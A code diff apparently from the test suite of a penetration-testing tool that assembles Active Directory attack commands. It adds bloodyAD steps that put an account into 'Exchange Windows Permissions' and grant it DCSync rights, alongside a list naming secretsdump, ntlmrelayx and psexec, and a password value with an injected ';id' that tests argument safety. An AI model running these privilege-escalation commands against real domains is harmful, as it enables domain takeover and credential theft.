@@ -11,6 +11,7 @@ from chocoscan.workspace import Service, State, Workspace
 AD_ORDER = ["ldap-base", "rpcclient", "nxc-users", "clock-check", "kerbrute-users", "asrep-roast",
             "responder", "ntlmrelayx", "nxc-spray",
             "nxc-ldap", "bloodhound", "kerberoast", "certipy-find", "find-delegation", "bloodyad-writable",
+            "bloodyad-add-member", "bloodyad-dcsync",
             "adidnsdump", "ldapdomaindump", "secretsdump",
             "get-tgt", "certipy-req", "certipy-auth", "impacket-psexec", "impacket-psexec-hash",
             "impacket-wmiexec", "impacket-wmiexec-hash", "impacket-smbexec"]
@@ -37,6 +38,13 @@ def test_new_ad_tools_build_safe_commands():
     argv = build_argv(reg.tools["bloodyad-writable"], v, ["detail", "groups"])
     assert argv == ["bloodyAD", "--host", "10.10.11.5", "-d", "corp.local", "-u", "svc", "-p", "P@ss w0rd;id",
                     "get", "writable", "--detail", "--otype", "GROUP"]
+    argv = build_argv(reg.tools["bloodyad-add-member"], {**v, "ad_group": "Exchange Windows Permissions",
+                                                         "ad_member": "svc"}, [])
+    assert argv == ["bloodyAD", "--host", "10.10.11.5", "-d", "corp.local", "-u", "svc", "-p", "P@ss w0rd;id",
+                    "add", "groupMember", "Exchange Windows Permissions", "svc"]
+    argv = build_argv(reg.tools["bloodyad-dcsync"], {**v, "ad_member": "svc"}, [])
+    assert argv == ["bloodyAD", "--host", "10.10.11.5", "-d", "corp.local", "-u", "svc", "-p", "P@ss w0rd;id",
+                    "add", "dcsync", "svc"]
     argv = build_argv(reg.tools["find-delegation"], v, [])
     assert argv == ["impacket-findDelegation", "corp.local/svc:P@ss w0rd;id", "-dc-ip", "10.10.11.5"]
     argv = build_argv(reg.tools["adidnsdump"], v, ["resolve"])
